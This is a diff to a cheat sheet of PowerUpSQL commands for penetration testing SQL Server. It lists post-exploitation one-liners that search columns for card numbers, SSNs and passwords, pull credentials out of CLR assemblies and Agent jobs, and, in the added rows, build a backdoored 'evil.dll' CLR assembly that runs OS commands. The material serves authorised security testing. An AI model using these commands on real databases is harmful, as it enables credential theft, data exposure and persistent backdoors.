@@ -46,8 +46,10 @@ Below is a list of some of the most common PowerUpSQL functions used during pent
 |Find sensitive data based on column name |`$Targets \|  Get-SQLColumnSampleDataThreaded –Verbose –Threads 10 –Keyword "credit,ssn,password" –SampleSize 2 –ValidateCC –NoDefaults`
 |Find sensitive data based on column name, but only target databases with transparent encryption|`$Targets \| Get-SQLDatabaseThreaded –Verbose –Threads 10 -NoDefaults \| Where-Object {$_.is_encrypted –eq “TRUE”} \| Get-SQLColumnSampleDataThreaded –Verbose –Threads 10 –Keyword “card, password” –SampleSize 2 –ValidateCC -NoDefaults`
 
-## Misc Post Exploitation Cheats
+## Miscellaneous Post Exploitation Cheats
 |Description|Command|
 |:--------------------------------|:-----------|
-|Export all custom CLR assemblies to DLLs. Can be decompiled offline. Often contain passwords and can be backdoored.|`$Results = Get-SQLStoredProcedureCLR -Verbose -Instance Server1\Instance1 -Username sa -Password 'P@ssword!' -ExportFolder c:\temp` <br>`$Results \| Out-GridView`
+|Export all custom CLR assemblies to DLLs. They can be decompiled offline, and often contain passwords. Also, they can be backdoored without too much effort.|`$Results = Get-SQLStoredProcedureCLR -Verbose -Instance Server1\Instance1 -Username sa -Password 'P@ssword!' -ExportFolder c:\temp` <br>`$Results \| Out-GridView`
+|Create a SQL command that can be used to import an existing (or backdoored) CLR assembly.|`Create-SQLFileCLRDll -Verbose -SourceDllPath c:\temp\evil.dll`
+|Create a DLL and SQL command that can be used to import a CLR assembly to execute OS commands.| `Create-SQLFileCLRDll -Verbose -ProcedureName runcmd -OutDir c:\temp -OutFile evil`
 |Dump contents of Agent jobs. Often contain passwords. Verbose output includes job summary data.|`$Results = Get-SQLAgentJob -Verbose -Instance Server1\Instance1 -Username sa -Password 'P@ssword!' ` <br>or<br>`$Results = Get-SQLInstanceDomain -Verbose \| Get-SQLAgentJob -Verbose -Username sa -Password 'P@ssword!'`<br>`$Results \| Out-GridView`
